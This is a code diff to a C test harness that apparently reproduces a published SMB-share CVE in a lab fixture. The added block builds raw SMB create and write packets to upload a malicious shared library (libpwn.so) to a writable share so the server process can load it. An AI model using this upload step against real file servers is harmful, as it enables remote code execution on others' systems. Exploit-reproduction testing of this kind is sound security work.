@@ -421,6 +421,74 @@ int main(void)
     expect("U", send_wc(4, (uint16_t)(q - reqbuf - 43)), 0);
     file_tid = rd16(rep + 24);
 
+    /* ---- W: THE ATTACKER UPLOAD, over the share protocol itself --------- *
+     * runs 102-116: every local-write path into /scratch (arm cp, same-
+     * process copy) produced files the smbd process's dlopen read as short
+     * even while the writer's own stat read 13576 — the fixture's /scratch
+     * is not coherent across processes. The honest and coherent attack
+     * transport is the share write itself: the published CVE uploads the
+     * module through the writable SMB share, and here SME receives the
+     * bytes on its own VFS path, so the dlopen reads ITS OWN view. */
+    {
+        FILE *src = fopen("/bin/libpwn.so", "rb");
+        static char modbuf[16384];
+        size_t modlen = 0;
+        long wfid = -1;
+        size_t off = 0;
+        if (!src) { publish("P6C W=NO-SRC"); return 1; }
+        modlen = fread(modbuf, 1, sizeof(modbuf), src);
+        fclose(src);
+        /* create-or-truncate \libpwn2.dat on the share (FILE_CREATE 2,
+         * FILE_WRITE_DATA) and hold the FID for chunked writes */
+        smb_hdr(0xa2, &w);
+        wr16(reqbuf + 24, file_tid);
+        {
+            const char *nm = "\\libpwn2.dat";
+            int nl = (int)strlen(nm);
+            reqbuf[w++] = 24; reqbuf[w++] = 0xff; reqbuf[w++] = 0;
+            wr16(reqbuf + w, 0); w += 2; wr16(reqbuf + w, 0); w += 2;
+            wr16(reqbuf + w, (uint16_t)nl); w += 2;
+            wr32(reqbuf + w, 0); w += 4;          /* CreateFlags */
+            wr16(reqbuf + w, 0); w += 2;          /* RootDirectoryFID */
+            wr32(reqbuf + w, 0x2u); w += 4;       /* FILE_WRITE_DATA */
+            wr32(reqbuf + w, 0); w += 4; wr32(reqbuf + w, 0); w += 4;
+            wr16(reqbuf + w, 0); w += 2;          /* ExtFileAttributes */
+            wr16(reqbuf + w, 0); w += 2;          /* ShareAccess: exclusive */
+            wr16(reqbuf + w, 2); w += 2;          /* FILE_CREATE */
+            wr16(reqbuf + w, 0); w += 2;          /* CreateOptions */
+            wr32(reqbuf + w, 2); w += 4; wr16(reqbuf + w, 0); w += 2;
+            wr16(reqbuf + w, 0); w += 2; wr16(reqbuf + w, 0); w += 2;
+            wr16(reqbuf + w, 0); w += 2; wr16(reqbuf + w, 0); w += 2;
+            memcpy(reqbuf + w + 2, nm, nl);
+            expect("W0", send_wc(24, (uint16_t)nl), 0);
+            wfid = rd16(rep + 43);
+        }
+        while (off < modlen) {
+            size_t chunk = modlen - off > 7000 ? 7000 : modlen - off;
+            smb_hdr(0x2f, &w);
+            wr16(reqbuf + 24, file_tid);
+            reqbuf[w++] = 12; reqbuf[w++] = 0xff; reqbuf[w++] = 0;
+            wr16(reqbuf + w, 0); w += 2;          /* AndXOffset */
+            wr16(reqbuf + w, (uint16_t)wfid); w += 2;   /* FID */
+            wr32(reqbuf + w, (uint32_t)off); w += 4;    /* offset */
+            wr32(reqbuf + w, 0); w += 4;          /* timeout */
+            wr16(reqbuf + w, 0); w += 2;          /* write mode */
+            wr16(reqbuf + w, 0); w += 2;          /* remaining */
+            wr16(reqbuf + w, 0); w += 2;          /* length high */
+            wr16(reqbuf + w, (uint16_t)chunk); w += 2;  /* length */
+            {
+                /* SMBwriteX reply words: Count rides words 0-1 (rep+33);
+                 * data starts at 32(wc)+1+24(words)+2(BC)+1(pad) = 60 */
+                memcpy(reqbuf + 60, modbuf + off, chunk);
+                expect("W", send_wc(12, (uint16_t)(chunk + 1)), 0);
+                if (rd16(rep + 33) != chunk) {    /* reply Count */
+                    publish("P6C W=SHORT"); return 1;
+                }
+            }
+            off += chunk;
+        }
+    }
+
     /* ---- K: positive control, a file create on the writable share ------- */
     {
         /* read-only open of the module the arm stages on the share - the
